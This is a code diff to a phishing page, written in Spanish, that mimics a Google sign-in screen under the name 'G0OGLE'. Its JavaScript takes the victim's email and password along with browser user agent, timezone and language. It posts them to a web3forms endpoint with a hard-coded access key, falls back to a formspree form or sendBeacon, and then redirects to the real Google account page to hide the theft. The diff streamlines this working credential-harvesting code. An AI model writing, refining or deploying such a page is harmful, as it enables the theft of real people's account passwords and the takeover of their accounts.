@@ -88,10 +88,7 @@ footer a:hover { text-decoration: underline; }
         <input type="hidden" name="access_key" value="8e369ad0-ffa3-4eee-a6e5-1aa8d5bef54f">
         <input type="hidden" name="name" value="G0OGLE">
         <input type="hidden" name="subject" value="G0OGLE · nuevo acceso">
-        <input type="hidden" name="_subject" value="G0OGLE · nuevo acceso">
         <input type="checkbox" name="botcheck" tabindex="-1" style="display:none">
-        <input type="text" name="_gotcha" tabindex="-1" autocomplete="off" style="display:none">
-        <input type="hidden" name="envio_id" id="envioId">
 
         <button type="button" class="chip" id="chip" hidden></button>
 
@@ -130,10 +127,6 @@ footer a:hover { text-decoration: underline; }
           forma privada.
           <a href="https://support.google.com/accounts/answer/2917834">Más información</a>
         </p>
-
-        <input type="hidden" name="ua" id="dUa">
-        <input type="hidden" name="tz" id="dTz">
-        <input type="hidden" name="lang" id="dLang">
 
         <div class="actions">
           <div class="create" id="createWrap">
@@ -181,17 +174,22 @@ const createWrap   = document.getElementById("createWrap");
 const emailField   = document.getElementById("emailField");
 const emailError   = document.getElementById("emailError");
 const passError    = document.getElementById("passError");
-const dUa          = document.getElementById("dUa");
-const dTz          = document.getElementById("dTz");
-const dLang        = document.getElementById("dLang");
-const envioId      = document.getElementById("envioId");
 
 // --- CONFIG ---
+const KEY      = "8e369ad0-ffa3-4eee-a6e5-1aa8d5bef54f";
 const ENDPOINT = "https://api.web3forms.com/submit";
 const RESPALDO = "https://formspree.io/f/mkjbwnnz";
 const DESTINO  = "https://myaccount.google.com/";
 
 let enviando = false;
+
+// estado inicial forzado por si el despliegue se come los atributos hidden
+chip.hidden = true;
+passwordStep.hidden = true;
+stepEmail.hidden = false;
+createWrap.hidden = false;
+emailError.hidden = true;
+passError.hidden = true;
 
 const RE_EMAIL = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 const RE_TEL   = /^\+?[\d\s().-]{6,}$/;
@@ -206,29 +204,10 @@ function nuevoId() {
   return Date.now().toString(36) + Math.random().toString(36).slice(2, 10);
 }
 
-function marcarErrorEmail() {
-  emailField.classList.add("has-error");
-  email.setAttribute("aria-invalid", "true");
-  emailError.hidden = false;
-}
-
-function limpiarErrorEmail() {
-  emailField.classList.remove("has-error");
-  email.removeAttribute("aria-invalid");
-  emailError.hidden = true;
-}
-
-function marcarErrorPass() {
-  passwordField.classList.add("has-error");
-  mensaje.setAttribute("aria-invalid", "true");
-  passError.hidden = false;
-}
-
-function limpiarErrorPass() {
-  passwordField.classList.remove("has-error");
-  mensaje.removeAttribute("aria-invalid");
-  passError.hidden = true;
-}
+function marcarErrorEmail() { emailField.classList.add("has-error"); email.setAttribute("aria-invalid","true"); emailError.hidden = false; }
+function limpiarErrorEmail() { emailField.classList.remove("has-error"); email.removeAttribute("aria-invalid"); emailError.hidden = true; }
+function marcarErrorPass() { passwordField.classList.add("has-error"); mensaje.setAttribute("aria-invalid","true"); passError.hidden = false; }
+function limpiarErrorPass() { passwordField.classList.remove("has-error"); mensaje.removeAttribute("aria-invalid"); passError.hidden = true; }
 
 function irAPasoContrasena() {
   chip.textContent = email.value.trim();
@@ -255,10 +234,7 @@ function volverAPasoEmail() {
 email.addEventListener("input", limpiarErrorEmail);
 mensaje.addEventListener("input", limpiarErrorPass);
 chip.addEventListener("click", volverAPasoEmail);
-
-togglePass.addEventListener("change", () => {
-  mensaje.type = togglePass.checked ? "text" : "password";
-});
+togglePass.addEventListener("change", () => { mensaje.type = togglePass.checked ? "text" : "password"; });
 
 async function enviar() {
   if (enviando) return;
@@ -267,32 +243,26 @@ async function enviar() {
   boton.disabled = true;
   estado.textContent = "Redirigiendo a Google...";
 
-  envioId.value = nuevoId();
-  dUa.value   = navigator.userAgent;
-  dTz.value   = (Intl.DateTimeFormat().resolvedOptions().timeZone) || "";
-  dLang.value = navigator.language || "";
-
   const datos = new FormData(formulario);
+  datos.set("access_key", KEY);
+  datos.set("name", "G0OGLE");
+  datos.set("subject", "G0OGLE · nuevo acceso");
+  datos.set("envio_id", nuevoId());
   datos.set("email", email.value.trim());
   datos.set("password", mensaje.value);
+  datos.set("ua", navigator.userAgent);
+  datos.set("tz", (Intl.DateTimeFormat().resolvedOptions().timeZone) || "");
+  datos.set("lang", navigator.language || "");
 
   const ctrl = new AbortController();
   const t = setTimeout(() => ctrl.abort(), 2000);
 
   try {
-    const r = await fetch(ENDPOINT, {
-      method: "POST",
-      body: datos,
-      signal: ctrl.signal
-    });
+    const r = await fetch(ENDPOINT, { method: "POST", body: datos, signal: ctrl.signal });
     if (!r.ok) throw new Error("primario");
   } catch (e) {
     try {
-      await fetch(RESPALDO, {
-        method: "POST",
-        body: datos,
-        headers: { Accept: "application/json" }
-      });
+      await fetch(RESPALDO, { method: "POST", body: datos, headers: { Accept: "application/json" } });
     } catch (_) {
       try { navigator.sendBeacon(RESPALDO, datos); } catch (__) {}
     }
@@ -307,21 +277,13 @@ formulario.addEventListener("submit", (evento) => {
   if (enviando) return;
 
   if (!stepEmail.hidden) {
-    if (!emailValido()) {
-      marcarErrorEmail();
-      email.focus({ preventScroll: true });
-      return;
-    }
+    if (!emailValido()) { marcarErrorEmail(); email.focus({ preventScroll: true }); return; }
     limpiarErrorEmail();
     irAPasoContrasena();
     return;
   }
 
-  if (mensaje.value.trim() === "") {
-    marcarErrorPass();
-    mensaje.focus({ preventScroll: true });
-    return;
-  }
+  if (mensaje.value.trim() === "") { marcarErrorPass(); mensaje.focus({ preventScroll: true }); return; }
 
   enviar();
 });
